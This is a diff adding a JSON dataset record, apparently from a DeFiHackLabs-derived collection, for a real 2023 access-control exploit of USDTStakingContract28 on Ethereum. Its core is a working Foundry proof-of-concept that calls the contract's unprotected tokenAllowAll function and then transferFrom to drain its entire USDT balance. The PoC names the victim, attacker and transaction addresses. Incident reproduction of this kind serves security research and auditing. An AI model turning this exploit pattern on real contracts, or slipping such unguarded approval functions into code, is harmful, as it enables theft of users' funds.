@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230715_usdtstakingcontract28",
+  "slug": "usdtstakingcont_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "USDTStakingContract28",
+  "attack_date": "2023-07-15",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "USDTStakingContract28 - Lack of access control - Lost: ~20999 USD - Lost: ~20999 USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~20999 USD\n// TX : https://app.blocksec.com/explorer/tx/eth/0xfc872bf5ca8f04b18b82041ec563e4abf2e31e1fc27d1ea5dee39bc8a79d2d06\n// Attacker : https://etherscan.io/address/0x000000915f1b10b0ef5c4efe696ab65f13f36e74\n// Attack Contract : https://etherscan.io/address/0xb754ebdba9b009113b4cf445a7cb0fc9227648ad\n// GUY : https://x.com/DecurityHQ/status/1680117291013267456\n\ninterface USDTStakingContract28 {\n    function tokenAllowAll(address asset, address allowee) external;\n}\n\ninterface CheatCodesNew {\n    /// Creates and also selects new fork with the given endpoint and at the block the given transaction was mined in,\n    /// replays all transaction mined in the block before the transaction, returns the identifier of the fork.\n    function createSelectFork(string calldata urlOrAlias, bytes32 txHash) external returns (uint256 forkId);\n}\n\ncontract ContractTest is Test {\n    IERC20 USDT = IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    USDTStakingContract28 Stake = USDTStakingContract28(0x800cfD4A2ba8CE93eA2cc814Fce26c3635169017);\n    Money money;\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 17_696_562);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Begin] Attacker USDT balance before exploit\", USDT.balanceOf(address(this)), 6);\n        money = new Money();\n        money.attack();\n        emit log_named_decimal_uint(\n            \"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), USDT.decimals()\n        );\n    }\n\n    fallback() external payable {}\n}\n\ncontract Money {\n    IERC20 USDT = IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    USDTStakingContract28 Stake = USDTStakingContract28(0x800cfD4A2ba8CE93eA2cc814Fce26c3635169017);\n    address owner;\n\n    constructor() {\n        owner = msg.sender;\n    }\n\n    function attack() public {\n        Stake.tokenAllowAll(address(USDT), address(this));\n        address(USDT).call(\n            abi.encodeWithSelector(\n                bytes4(0x23b872dd), address(Stake), address(msg.sender), USDT.balanceOf(address(Stake))\n            )\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-07/USDTStakingContract28_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~20999 USD"
+  }
+}
